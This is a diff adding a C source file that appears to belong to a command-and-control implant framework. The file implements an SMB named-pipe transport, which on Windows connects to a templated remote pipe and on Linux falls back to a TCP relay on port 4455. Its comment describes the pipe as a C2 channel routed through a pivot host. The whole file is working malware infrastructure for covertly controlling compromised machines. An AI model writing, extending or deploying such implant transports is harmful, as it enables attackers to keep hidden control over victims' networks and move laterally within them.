@@ -1,0 +1,162 @@
+#include "transport_smb.h"
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+/* SMB named pipe transport — Windows only.
+   Uses a named pipe on a remote host as a C2 channel.
+   The pipe server runs on a pivot host or the C2 itself. */
+
+#define SMB_PIPE_HOST "{{ config.smb_host | default('.') }}"
+#define SMB_PIPE_NAME "{{ config.smb_pipe | default('grvt') }}"
+#define SMB_TIMEOUT   15000
+
+#ifdef _WIN32
+#include <windows.h>
+
+static char *smb_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+    char pipe_path[512];
+    snprintf(pipe_path, sizeof(pipe_path), "\\\\%s\\pipe\\%s",
+             SMB_PIPE_HOST, SMB_PIPE_NAME);
+
+    HANDLE pipe = INVALID_HANDLE_VALUE;
+    for (int tries = 0; tries < 3; tries++) {
+        pipe = CreateFileA(pipe_path, GENERIC_READ | GENERIC_WRITE,
+                           0, NULL, OPEN_EXISTING, 0, NULL);
+        if (pipe != INVALID_HANDLE_VALUE) break;
+        if (GetLastError() != ERROR_PIPE_BUSY) return NULL;
+        WaitNamedPipeA(pipe_path, SMB_TIMEOUT);
+    }
+    if (pipe == INVALID_HANDLE_VALUE) return NULL;
+
+    DWORD mode = PIPE_READMODE_MESSAGE;
+    SetNamedPipeHandleState(pipe, &mode, NULL, NULL);
+
+    /* Pack: path\nhdrs\nbody */
+    int meta_len = (int)strlen(path) + 1 + (hdrs ? (int)strlen(hdrs) : 0) + 1;
+    int total = meta_len + body_len;
+    unsigned char *pkt = (unsigned char *)calloc(1, total);
+    int pos = 0;
+    memcpy(pkt + pos, path, strlen(path)); pos += (int)strlen(path);
+    pkt[pos++] = '\n';
+    if (hdrs) { memcpy(pkt + pos, hdrs, strlen(hdrs)); pos += (int)strlen(hdrs); }
+    pkt[pos++] = '\n';
+    if (body && body_len > 0) memcpy(pkt + pos, body, body_len);
+
+    DWORD written;
+    BOOL ok = WriteFile(pipe, pkt, total, &written, NULL);
+    free(pkt);
+    if (!ok) { CloseHandle(pipe); return NULL; }
+
+    /* Read response */
+    char *result = NULL;
+    int rlen = 0;
+    char buf[4096];
+    DWORD rd;
+    while (ReadFile(pipe, buf, sizeof(buf), &rd, NULL) && rd > 0) {
+        result = (char *)realloc(result, rlen + rd + 1);
+        memcpy(result + rlen, buf, rd);
+        rlen += rd;
+    }
+    /* Also check for ERROR_MORE_DATA */
+    while (GetLastError() == ERROR_MORE_DATA) {
+        if (!ReadFile(pipe, buf, sizeof(buf), &rd, NULL) || rd == 0) break;
+        result = (char *)realloc(result, rlen + rd + 1);
+        memcpy(result + rlen, buf, rd);
+        rlen += rd;
+    }
+
+    CloseHandle(pipe);
+
+    if (result) result[rlen] = '\0';
+    if (resp_len) *resp_len = rlen;
+    return result;
+}
+
+#else /* Linux — SMB pipe via smbclient or direct socket */
+
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <netdb.h>
+
+static char *smb_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+    /* On Linux, use a simple TCP connection to the SMB pipe relay.
+       The server exposes a TCP socket that bridges to the pipe protocol. */
+    char host_buf[256];
+    strncpy(host_buf, SMB_PIPE_HOST, sizeof(host_buf) - 1);
+    host_buf[sizeof(host_buf)-1] = '\0';
+    if (host_buf[0] == '.' && host_buf[1] == '\0')
+        strcpy(host_buf, "127.0.0.1");
+
+    struct sockaddr_in srv;
+    memset(&srv, 0, sizeof(srv));
+    srv.sin_family = AF_INET;
+    srv.sin_port = htons({{ config.smb_port | default(4455) }});
+
+    struct hostent *he = gethostbyname(host_buf);
+    if (!he) return NULL;
+    memcpy(&srv.sin_addr, he->h_addr_list[0], he->h_length);
+
+    int sock = socket(AF_INET, SOCK_STREAM, 0);
+    if (sock < 0) return NULL;
+
+    struct timeval tv = { 15, 0 };
+    setsockopt(sock, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+    setsockopt(sock, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv));
+
+    if (connect(sock, (struct sockaddr *)&srv, sizeof(srv)) != 0) {
+        close(sock);
+        return NULL;
+    }
+
+    /* Pack: path\nhdrs\nbody */
+    int meta_len = (int)strlen(path) + 1 + (hdrs ? (int)strlen(hdrs) : 0) + 1;
+    int total = meta_len + body_len;
+
+    /* Send length-prefixed message */
+    unsigned char len_hdr[4];
+    len_hdr[0] = (total >> 24) & 0xff;
+    len_hdr[1] = (total >> 16) & 0xff;
+    len_hdr[2] = (total >> 8) & 0xff;
+    len_hdr[3] = total & 0xff;
+    send(sock, (const char *)len_hdr, 4, 0);
+
+    unsigned char *pkt = (unsigned char *)calloc(1, total);
+    int pos = 0;
+    memcpy(pkt + pos, path, strlen(path)); pos += (int)strlen(path);
+    pkt[pos++] = '\n';
+    if (hdrs) { memcpy(pkt + pos, hdrs, strlen(hdrs)); pos += (int)strlen(hdrs); }
+    pkt[pos++] = '\n';
+    if (body && body_len > 0) memcpy(pkt + pos, body, body_len);
+
+    send(sock, (const char *)pkt, total, 0);
+    free(pkt);
+
+    /* Read length-prefixed response */
+    if (recv(sock, (char *)len_hdr, 4, MSG_WAITALL) != 4) {
+        close(sock);
+        return NULL;
+    }
+    int rlen = (len_hdr[0] << 24) | (len_hdr[1] << 16) | (len_hdr[2] << 8) | len_hdr[3];
+    if (rlen <= 0 || rlen > 10 * 1024 * 1024) { close(sock); return NULL; }
+
+    char *result = (char *)calloc(1, rlen + 1);
+    int got_total = 0;
+    while (got_total < rlen) {
+        int got = (int)recv(sock, result + got_total, rlen - got_total, 0);
+        if (got <= 0) { free(result); close(sock); return NULL; }
+        got_total += got;
+    }
+
+    close(sock);
+    if (resp_len) *resp_len = rlen;
+    return result;
+}
+
+#endif
+
+const transport_t tr_smb = { "smb", smb_request };
